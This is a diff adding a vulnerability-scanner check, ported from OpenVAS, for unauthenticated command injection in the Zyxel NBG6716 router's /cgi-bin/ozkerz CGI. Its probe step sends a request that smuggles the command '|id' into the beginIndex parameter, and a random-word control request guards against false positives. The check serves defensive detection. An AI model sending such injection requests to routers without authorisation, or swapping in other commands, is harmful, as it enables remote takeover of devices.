@@ -1,0 +1,104 @@
+# Zyxel NBG6716 — command injection in /cgi-bin/ozkerz (no CVE)
+#
+# The ozkerz CGI of the Zyxel NBG6716 router puts the "beginIndex" parameter on a shell command line,
+# so "|id" runs the id command as the web server's user.
+#
+# Detection (QoD 97, category rce):
+#   1. GET /cgi-bin/luci must show the NBG6716 login page ("NBG6716 - Login" title and "Model:NBG6716")
+#   2. GET /cgi-bin/ozkerz?eventFlows=1&beginIndex=|id&endIndex= (raw HTTP/1.0, the | sent as is) must
+#      return the id output "uid=N(...) gid=N(...)". Control: the same request with a random word instead
+#      of id must NOT return it, so a server that prints id output for any request is not reported.
+# The id command only prints the identity of the web server's user; nothing is written or changed.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_zyxel_nbg6716_rce_vuln.nasl (GPL-2.0-only).
+# Improvement: random-word control request (the NASL has none).
+uid: b6bc3443-0712-41ef-b860-f3fdb7cfc2cb
+name: "Zyxel NBG6716 ozkerz command injection"
+description: |
+  The /cgi-bin/ozkerz script of the Zyxel NBG6716 router passes the beginIndex parameter to a shell, which allows
+  an unauthenticated attacker to run commands on the device.
+
+  The test first recognises the NBG6716 login page, then requests ozkerz with beginIndex=|id and reports the
+  router when the reply contains the output of the id command. A request that pipes a random word instead of id
+  is sent as a control, so servers that print id output for every request are not reported. Only the identity of the
+  web server user is printed; nothing is changed on the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.25
+tags: [zyxel, nbg6716, router, command-injection, rce]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ w: "noctis" + rand_hex(5) }
+    store_as: g
+
+  - id: init-l
+    action: set_var
+    var_name: l
+    var_value: {status: 0, body: ""}
+
+  - id: login
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "/cgi-bin/luci"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: l
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /cgi-bin/ozkerz?eventFlows=1&beginIndex=|id&endIndex= HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "l.status == 200 && l.body.contains(\"title>NBG6716 - Login</title>\") && l.body.contains(\"Model:NBG6716\")"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /cgi-bin/ozkerz?eventFlows=1&beginIndex=|{{g.w}}&endIndex= HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && type_of(p.banner) == \"string\" && egrep(\"uid=[0-9]+.*gid=[0-9]+\", p.banner) != \"\""
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let re = "uid=[0-9]+.*gid=[0-9]+";
+      #{ hit: egrep(re, pb) != "" && c.connected == true && egrep(re, cb) == "" }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Zyxel NBG6716 ozkerz command injection"
+        description: "GET /cgi-bin/ozkerz?...beginIndex=|id on an NBG6716 router returned the output of the id command, while the same request with a random word did not."
+        remediation: "Update the router firmware to the latest release and do not expose its web interface to untrusted networks."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "beginIndex=|id returned id command output (uid=... gid=...)"
+      stop: true
